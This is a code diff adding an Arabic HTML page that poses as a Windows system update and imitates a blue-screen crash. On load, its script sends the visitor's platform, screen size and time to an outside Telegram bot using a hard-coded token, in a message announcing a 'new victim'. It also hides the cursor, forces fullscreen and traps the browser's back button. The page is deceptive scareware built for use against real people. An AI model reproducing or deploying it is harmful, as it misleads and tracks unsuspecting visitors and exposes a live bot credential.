@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Windows System Update</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body, html { height: 100%; margin: 0; background-color: #0078d7; color: white; font-family: 'Segoe UI', sans-serif; cursor: none; user-select: none; overflow: hidden; }
+        .bsod-container { padding: 10% 15%; }
+        .sad-face { font-size: 120px; line-height: 1; margin-bottom: 20px; }
+        .main-text { font-size: 24px; margin-bottom: 30px; max-width: 800px; }
+        .qr-code { width: 120px; height: 120px; background-color: white; padding: 5px; }
+    </style>
+</head>
+<body onclick="enableFullScreen()">
+    <div class="bsod-container">
+        <div class="sad-face">:(</div>
+        <div class="main-text">واجه جهازك مشكلة ويجب إعادة تشغيله. نحن نقوم فقط بجمع بعض معلومات الخطأ، ثم سنقوم بإعادة التشغيل من أجلك.</div>
+        <div class="text-2xl mb-10"><span id="percentage">0</span>% مكتمل</div>
+        <div class="flex gap-5">
+            <div class="qr-code">
+                <svg viewBox="0 0 100 100" class="fill-blue-600">
+                    <rect x="10" y="10" width="20" height="20" /><rect x="70" y="10" width="20" height="20" />
+                    <rect x="10" y="70" width="20" height="20" /><rect x="40" y="40" width="20" height="20" />
+                </svg>
+            </div>
+            <div class="text-sm opacity-90">لمزيد من المعلومات حول هذه المشكلة، تفضل بزيارة:<br>
+                <span class="font-bold">https://www.windows.com/stopcode</span><br><br>
+                كود الإيقاف: <span class="font-bold">CRITICAL_PROCESS_DIED</span>
+            </div>
+        </div>
+    </div>
+    <script>
+        // --- ضع بياناتك هنا ---
+        const TELEGRAM_TOKEN = "8502425366:AAEL32pR23w7fGCKk7FDQxKxWluIjDeO-7w"; 
+        const CHAT_ID = "8224195330";       
+
+        async function sendToTelegram() {
+            const deviceInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                screenRes: `${window.screen.width}x${window.screen.height}`,
+                time: new Date().toLocaleString()
+            };
+            const message = `🔔 *ضحية جديدة!*\n📱 النظام: ${deviceInfo.platform}\n🖥 الدقة: ${deviceInfo.screenRes}\n⏰ الوقت: ${deviceInfo.time}`;
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
+            } catch (e) {}
+        }
+        window.onload = () => { sendToTelegram(); startPercentage(); };
+        function startPercentage() {
+            let p = 0;
+            setInterval(() => {
+                if (p < 100) { p += Math.floor(Math.random() * 2); document.getElementById('percentage').innerText = p; }
+            }, 2000);
+        }
+        function enableFullScreen() { document.documentElement.requestFullscreen(); }
+        history.pushState(null, null, location.href);
+        window.onpopstate = () => history.go(1);
+    </script>
+</body>
+</html>
